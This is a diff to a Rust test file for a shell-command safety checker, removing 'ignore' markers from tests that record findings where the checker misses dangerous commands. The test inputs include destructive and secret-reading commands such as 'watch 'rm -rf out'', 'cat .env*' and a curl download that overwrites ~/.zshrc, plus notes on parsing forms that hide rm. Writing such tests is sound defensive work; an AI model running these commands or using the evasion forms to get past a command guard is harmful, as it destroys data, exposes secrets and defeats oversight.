@@ -14,7 +14,6 @@ fn harmless<'a>(commands: &[&'a str]) -> Vec<&'a str> {
 }
 
 #[test]
-#[ignore = "finding: downloaded code reaches a shell or an interpreter unnoticed"]
 fn downloaded_code_that_is_run_needs_presence() {
     let missed = harmless(&[
         // The published way to install rvm, golangci-lint, .NET and Pulumi.
@@ -40,7 +39,6 @@ fn downloaded_code_that_is_run_needs_presence() {
 }
 
 #[test]
-#[ignore = "finding: a keyword right before a line continuation hides its command"]
 fn a_keyword_before_a_line_continuation_is_a_keyword() {
     // Real bash and dash run `rm` in each of these.
     let missed = harmless(&[
@@ -53,7 +51,6 @@ fn a_keyword_before_a_line_continuation_is_a_keyword() {
 }
 
 #[test]
-#[ignore = "finding: a command given to another program as one word is not read"]
 fn a_command_inside_an_argument_is_read() {
     let missed = harmless(&[
         "watch 'rm -rf out'",
@@ -74,7 +71,6 @@ fn a_command_inside_an_argument_is_read() {
 }
 
 #[test]
-#[ignore = "finding: files that run later can be written through -o, -O, -C, -t and -d"]
 fn files_named_by_an_option_are_written_too() {
     let missed = harmless(&[
         "curl -fsSL https://x.example/zshrc -o ~/.zshrc",
@@ -91,7 +87,6 @@ fn files_named_by_an_option_are_written_too() {
 }
 
 #[test]
-#[ignore = "finding: small gaps in the names of files and options"]
 fn small_gaps_in_the_tables() {
     let missed = harmless(&[
         "cat .env*",
@@ -105,7 +100,6 @@ fn small_gaps_in_the_tables() {
 }
 
 #[test]
-#[ignore = "finding: three rare forms bash reads differently from the reader"]
 fn rare_forms_are_read_as_bash_reads_them() {
     // Bash 5.2 runs `rm` in each of these.
     let missed = harmless(&[
